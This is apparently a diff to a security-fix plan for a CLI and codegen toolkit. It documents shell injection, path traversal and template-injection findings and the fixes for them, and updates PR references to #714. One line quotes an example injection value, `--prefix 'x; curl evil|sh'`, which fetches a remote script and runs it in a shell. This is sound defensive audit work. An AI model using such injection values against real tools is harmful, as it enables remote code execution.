@@ -273,9 +273,9 @@ slots.
 
 ---
 
-## Phase 4 — CLI / codegen injection — ✅ done, in review (PR #P4)
+## Phase 4 — CLI / codegen injection — ✅ done, in review (PR #714)
 
-### 4.1 Shell injection in `create-crouton` — ✅ done (PR #P4)
+### 4.1 Shell injection in `create-crouton` — ✅ done (PR #714)
 
 `packages/create-crouton/src/runner.ts:563` interpolates `prefix` (from `--prefix`) into an
 `execSync` shell string; `cleanPath` (`runner.ts:59-67`) blocks `..`/absolute paths but not shell
@@ -285,28 +285,28 @@ metacharacters → `--prefix 'x; curl evil|sh'` runs arbitrary commands.
 Same treatment for `packages/crouton-codegen/src/prisma-shell.ts:62` (drop `shell: true` on Windows
 by resolving `.cmd` explicitly).
 
-### 4.2 Validate the project name — ✅ done (PR #P4)
+### 4.2 Validate the project name — ✅ done (PR #714)
 
 `packages/create-crouton/src/runner.ts:253-261` never validates `name`, unlike
 `add-project.ts:50,143-156` (`NAME_RE = /^[a-z][a-z0-9-]*$/`). A name with `../` escapes the target
 dir, and template rendering (`lib/render.ts:4-8`) is non-escaping, so `"`/newlines inject into
 generated `package.json`/`nx.json`/compose/Dockerfiles. Apply `NAME_RE` and escape template values.
 
-### 4.3 `create datasource` flags bypass validation — ✅ done (PR #P4)
+### 4.3 `create datasource` flags bypass validation — ✅ done (PR #714)
 
 `packages/crouton-cli/src/create-datasource/runner.ts:66-89` validates `--name` only in the
 interactive prompt; the flag path is unvalidated and flows into paths and generated TypeScript
 (`datasource-scaffold.ts:98,128`). `--url-env` is interpolated unescaped into generated code
 (`datasource-scaffold.ts:181,224`). Validate both with the same name regex / env-var regex.
 
-### 4.4 `serializeSchemaTs` interpolation — ✅ done (PR #P4)
+### 4.4 `serializeSchemaTs` interpolation — ✅ done (PR #714)
 
 `packages/crouton-codegen/src/serialize.ts:13-17` interpolates `exportName`/`importPath` into
 generated TS unescaped. Config-controlled today, but escape/validate before it becomes reachable.
 
 ---
 
-### Phase 4 — what shipped (PR #P4, branch `claude/fix/security-phase4-cli`)
+### Phase 4 — what shipped (PR #714, branch `claude/fix/security-phase4-cli`)
 
 | Item | Commit | What changed | Deviation from the proposal above |
 | ---- | ------ | ------------ | --------------------------------- |
